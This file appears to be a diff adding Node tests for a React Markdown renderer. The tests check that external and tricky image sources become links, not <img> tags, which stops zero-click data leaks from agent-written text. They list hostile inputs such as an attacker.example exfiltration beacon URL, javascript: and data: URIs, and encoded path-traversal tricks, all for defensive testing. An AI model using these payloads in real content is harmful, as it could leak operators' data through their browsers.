@@ -1,0 +1,102 @@
+import assert from "node:assert/strict";
+import { register } from "node:module";
+import test from "node:test";
+import { createElement } from "react";
+import { renderToStaticMarkup } from "react-dom/server";
+
+// markdown.tsx reads the UI locale through a React hook that needs a provider
+// and a bundler. Stub it so the behaviour tests run under plain `node --test`.
+const uiStub = `data:text/javascript,${encodeURIComponent(`
+  export function useUITranslation() {
+    return { ui: (key) => key, liveUI: (key) => key };
+  }
+`)}`;
+register(
+  `data:text/javascript,${encodeURIComponent(`
+    export async function resolve(specifier, context, next) {
+      if (specifier === "@/i18n/use-ui-translation") {
+        return { url: ${JSON.stringify(uiStub)}, shortCircuit: true };
+      }
+      return next(specifier, context);
+    }
+  `)}`,
+);
+
+// Markdown renders agent and target text. An image there is fetched by the operator's
+// browser as soon as it renders, so off-origin images must become links instead.
+const md = await import("@/components/markdown");
+
+function render(text) {
+  return renderToStaticMarkup(createElement(md.Markdown, { text }));
+}
+
+test("an external image renders as a link with its alt text and URL, not an <img>", () => {
+  const url = "https://attacker.example/leak?data=SECRET";
+  const html = render(`see ![beacon](${url})`);
+  assert.doesNotMatch(html, /<img/);
+  assert.match(html, /<a [^>]*href="https:\/\/attacker\.example\/leak\?data=SECRET"/);
+  assert.match(html, /beacon/);
+  assert.match(html, /attacker\.example\/leak\?data=SECRET<\/span>/);
+});
+
+test("same-origin images under /api/ and /uploads/ render", () => {
+  assert.match(
+    render("![shot](/api/tasks/1/files/a.png)"),
+    /<img [^>]*src="\/api\/tasks\/1\/files\/a\.png"[^>]*alt="shot"/,
+  );
+  assert.match(render("![up](/uploads/x.png?v=2)"), /<img [^>]*src="\/uploads\/x\.png\?v=2"/);
+});
+
+test("tricky image URLs do not render an <img>", () => {
+  for (const src of [
+    "//evil.example/api/x.png",
+    "/\\evil.example/api/x.png",
+    "http://evil.example/api/x.png",
+    "javascript:alert(1)",
+    "data:image/png;base64,AAAA",
+    "/api/../evil.png",
+    "/uploads/../../evil.png",
+    "/api/%2e%2e/evil.png",
+    "/api/..%2fevil.png",
+    "/api/..%2Fevil.png",
+    "/uploads/%5c..%5cevil.png",
+    "/apix/a.png",
+    "/static/a.png",
+    "/logo.png",
+  ]) {
+    assert.doesNotMatch(render(`![a](${src})`), /<img/, src);
+  }
+});
+
+test("sameOriginImageSrc allows only same-origin /api/ and /uploads/ paths", () => {
+  const origin = "http://127.0.0.1:8080";
+  const allow = md.sameOriginImageSrc;
+  assert.equal(allow("/api/a.png", origin), "/api/a.png");
+  assert.equal(allow("/uploads/a.png#x", origin), "/uploads/a.png#x");
+  assert.equal(allow("http://127.0.0.1:8080/api/a.png", origin), "/api/a.png");
+  assert.equal(allow("/uploads/../api/a.png", origin), "/api/a.png");
+  assert.equal(allow("/api/a.png", undefined), "/api/a.png");
+
+  for (const src of [
+    undefined,
+    "",
+    "http://127.0.0.1:8081/api/a.png",
+    "https://127.0.0.1:8080/api/a.png",
+    "http://127.0.0.1:8080/logo.png",
+    "//127.0.0.2/api/a.png",
+    "/\t/evil.example/api/a.png",
+    "/\\evil.example/api/a.png",
+    "\\\\evil.example/api/a.png",
+    "/api\\..\\..\\evil.png",
+    "javascript:alert(1)",
+    "data:image/png;base64,AAAA",
+    `blob:${origin}/0b6e6c1e-0000-4000-8000-000000000000`,
+    "/api/..%2f..%2fevil.png",
+    "http://user:pass@127.0.0.1:8080/api/a.png",
+    "http://user@127.0.0.1:8080/api/a.png",
+  ]) {
+    assert.equal(allow(src, origin), undefined, String(src));
+  }
+  // Without a known page origin an absolute URL is never trusted.
+  assert.equal(allow("http://127.0.0.1:8080/api/a.png", undefined), undefined);
+});
